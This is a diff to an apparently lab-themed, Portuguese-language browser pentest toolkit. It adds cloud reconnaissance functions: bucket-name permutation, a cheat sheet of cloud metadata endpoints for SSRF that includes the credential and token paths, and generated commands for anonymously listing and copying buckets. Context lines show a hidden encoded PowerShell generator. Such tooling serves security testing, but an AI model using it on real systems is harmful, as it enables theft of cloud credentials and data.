@@ -1,7 +1,7 @@
 <!DOCTYPE html>
 <html lang="pt-BR">
 <head>
-<script data-almayer-shim>window.__SNAPSHOT_VERSION__='988c1eb';
+<script data-almayer-shim>window.__SNAPSHOT_VERSION__='a6c8ab0';
 /* ──────────────────────────────────────────────────────────────────────────
  * app-shim — injetado no TOPO do snapshot (app/index.html) pelo sync.
  * Roda ANTES de qualquer código do site. Objetivo: deixar o AlmayerWiki rodar
@@ -5153,6 +5153,24 @@ marines!</textarea>
             <option value="env">Environment Variables</option>
           </select>
           <button onclick="dockerEscape()" style="width:100%;background:#2a0010;border:1px solid #e06c75;color:#e06c75;padding:8px;font-family:monospace;cursor:pointer;border-radius:4px">🐳 Escape</button>
+        </div>
+      </div>
+      <h3 style="color:#f0a000;margin:14px 0 8px">🧰 Cloud recon (reais, puro cliente)</h3>
+      <div style="display:grid;grid-template-columns:1fr 1fr 1fr;gap:12px;margin-bottom:12px">
+        <div>
+          <h4 style="color:#f0a000;margin:0 0 6px">🪣 Buckets (permutações)</h4>
+          <input id="bkt-name" value="weyland" placeholder="empresa/projeto" style="width:100%;background:#1e2030;border:1px solid #3c3c5c;color:#abb2bf;padding:6px 8px;font-family:monospace;border-radius:4px;box-sizing:border-box;margin-bottom:4px">
+          <button onclick="bucketPerm()" style="width:100%;background:#2a1a00;border:1px solid #f0a000;color:#f0a000;padding:7px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.82em">🪣 Gerar nomes + URLs</button>
+        </div>
+        <div>
+          <h4 style="color:#e06c75;margin:0 0 6px">☁ Metadata (SSRF)</h4>
+          <div style="font-size:.78em;color:#abb2bf;margin-bottom:4px">endpoints IMDS de cada nuvem</div>
+          <button onclick="cloudMeta()" style="width:100%;background:#1a0000;border:1px solid #e06c75;color:#e06c75;padding:7px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.82em">☁ Listar endpoints</button>
+        </div>
+        <div>
+          <h4 style="color:#98c379;margin:0 0 6px">🔍 Checar acesso público</h4>
+          <input id="bkt-check" value="weyland-backups" placeholder="nome do bucket" style="width:100%;background:#1e2030;border:1px solid #3c3c5c;color:#abb2bf;padding:6px 8px;font-family:monospace;border-radius:4px;box-sizing:border-box;margin-bottom:4px">
+          <button onclick="bucketCheck()" style="width:100%;background:#0a2a0a;border:1px solid #98c379;color:#98c379;padding:7px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.82em">🔍 Gerar comandos</button>
         </div>
       </div>
       <div id="cloud-output" class="tool-out" style="min-height:180px;white-space:pre-wrap">Cloud suite aguardando...</div>
@@ -10961,6 +10979,95 @@ function psEncode() {
   html += '<span class="t-dim">powershell -NoP -W Hidden -Enc ' + b64 + '</span>\n';
   html += '<span class="t-dim">decodifica: [Text.Encoding]::Unicode.GetString([Convert]::FromBase64String(\'' + b64 + '\'))</span>\n';
   if (s === 'whoami') html += '\n<span class="t-warn">vetor: -enc de "whoami" = dwBoAG8AYQBtAGkA ✓</span>\n';
+  out.innerHTML = html;
+}
+// ---- Cloud recon reais (buckets / metadata / checagem pública) ----
+// Gera nomes candidatos de bucket e as URLs de S3/GCS/Azure para cada um.
+function bucketPerm() {
+  var out = document.getElementById('cloud-output');
+  var base = (document.getElementById('bkt-name').value || '').trim().toLowerCase().replace(/[^a-z0-9-]/g, '');
+  if (!base) { out.innerHTML = '<span class="t-err">Informe o nome base (empresa/projeto).</span>'; return; }
+  var suf = ['', 'dev', 'prod', 'staging', 'test', 'backup', 'backups', 'assets', 'static', 'media', 'uploads', 'logs', 'data', 'db', 'private', 'public', 'files', 'cdn', 'web', 'images'];
+  var names = [];
+  suf.forEach(function(s){
+    names.push(s ? base + '-' + s : base);
+    if (s) { names.push(base + s); names.push(s + '-' + base); }
+  });
+  names = _dedupLower(names);
+  var urls = [];
+  names.forEach(function(n){
+    urls.push('https://' + n + '.s3.amazonaws.com/            # AWS S3 (virtual-host)');
+    urls.push('https://storage.googleapis.com/' + n + '/      # GCS');
+    urls.push('https://' + n + '.blob.core.windows.net/       # Azure Blob');
+  });
+  function E(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+  var html = '<span class="t-ok">Buckets candidatos · ' + names.length + ' nomes (' + urls.length + ' URLs)</span>\n';
+  html += '<span class="t-dim">verifique de verdade (muitos retornam 403=existe, 404=não) — só em alvos autorizados</span>\n\n';
+  html += '<span class="t-warn">nomes:</span>\n<span style="color:#abb2bf">' + E(names.join('  ')) + '</span>\n\n';
+  html += '<span class="t-warn">URLs:</span>\n<span style="color:#f0a000">' + E(urls.join('\n')) + '</span>\n';
+  try { var b = new Blob([names.join('\n')+'\n'],{type:'text/plain'}); html += '\n<a href="'+URL.createObjectURL(b)+'" download="buckets.txt" style="color:#4ec9b0;text-decoration:underline">⬇ baixar buckets.txt</a>\n'; } catch(e){}
+  out.innerHTML = html;
+}
+// Cheat-sheet real de endpoints de metadados (IMDS) por nuvem — alvos de SSRF.
+function cloudMeta() {
+  var out = document.getElementById('cloud-output');
+  var blocks = [
+    ['AWS IMDSv1', [
+      'http://169.254.169.254/latest/meta-data/',
+      'http://169.254.169.254/latest/meta-data/iam/security-credentials/',
+      'http://169.254.169.254/latest/user-data/'
+    ]],
+    ['AWS IMDSv2 (precisa de token)', [
+      'TOKEN=$(curl -s -X PUT "http://169.254.169.254/latest/api/token" -H "X-aws-ec2-metadata-token-ttl-seconds: 21600")',
+      'curl -s -H "X-aws-ec2-metadata-token: $TOKEN" http://169.254.169.254/latest/meta-data/iam/security-credentials/'
+    ]],
+    ['GCP (header obrigatório)', [
+      'http://metadata.google.internal/computeMetadata/v1/   # Header: Metadata-Flavor: Google',
+      'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token'
+    ]],
+    ['Azure (header + api-version)', [
+      'http://169.254.169.254/metadata/instance?api-version=2021-02-01   # Header: Metadata: true',
+      'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/'
+    ]],
+    ['DigitalOcean / Alibaba / Oracle', [
+      'http://169.254.169.254/metadata/v1/   # DigitalOcean',
+      'http://100.100.100.200/latest/meta-data/   # Alibaba',
+      'http://192.0.0.192/opc/v1/instance/   # Oracle OCI'
+    ]]
+  ];
+  function E(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+  var html = '<span class="t-ok">Endpoints de metadados (IMDS) — alvos de SSRF</span>\n<span class="t-dim">use só em ambientes autorizados</span>\n', flat = [];
+  blocks.forEach(function(bk){
+    html += '\n<span class="t-warn">' + E(bk[0]) + '</span>\n';
+    bk[1].forEach(function(u){ html += '<span style="color:#e06c75">' + E(u) + '</span>\n'; flat.push(u); });
+  });
+  try { var b = new Blob([flat.join('\n')+'\n'],{type:'text/plain'}); html += '\n<a href="'+URL.createObjectURL(b)+'" download="imds-endpoints.txt" style="color:#4ec9b0;text-decoration:underline">⬇ baixar imds-endpoints.txt</a>\n'; } catch(e){}
+  out.innerHTML = html;
+}
+// Gera comandos reais para checar acesso público de um bucket (S3/GCS/Azure).
+function bucketCheck() {
+  var out = document.getElementById('cloud-output');
+  var n = (document.getElementById('bkt-check').value || '').trim().toLowerCase().replace(/[^a-z0-9.-]/g, '');
+  if (!n) { out.innerHTML = '<span class="t-err">Informe o nome do bucket.</span>'; return; }
+  var lines = [
+    '# AWS S3 — listagem anônima e via CLI sem credenciais',
+    'curl -s "https://' + n + '.s3.amazonaws.com/?list-type=2"',
+    'aws s3 ls s3://' + n + '/ --no-sign-request',
+    'aws s3 cp s3://' + n + '/arquivo.txt . --no-sign-request',
+    '',
+    '# Google Cloud Storage',
+    'curl -s "https://storage.googleapis.com/' + n + '/"',
+    'gsutil ls gs://' + n + '/',
+    '',
+    '# Azure Blob (precisa do container)',
+    'curl -s "https://' + n + '.blob.core.windows.net/CONTAINER?restype=container&comp=list"',
+    '',
+    '# interpretação: 200=listável(!), 403=existe mas negado, 404=não existe'
+  ];
+  function E(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+  var html = '<span class="t-ok">Checagem de acesso público — ' + E(n) + '</span>\n<span class="t-dim">rode só contra buckets que você pode testar</span>\n\n';
+  html += '<span style="color:#98c379">' + E(lines.join('\n')) + '</span>\n';
+  try { var b = new Blob([lines.join('\n')+'\n'],{type:'text/plain'}); html += '\n<a href="'+URL.createObjectURL(b)+'" download="bucket-check.sh" style="color:#4ec9b0;text-decoration:underline">⬇ baixar bucket-check.sh</a>\n'; } catch(e){}
   out.innerHTML = html;
 }
 
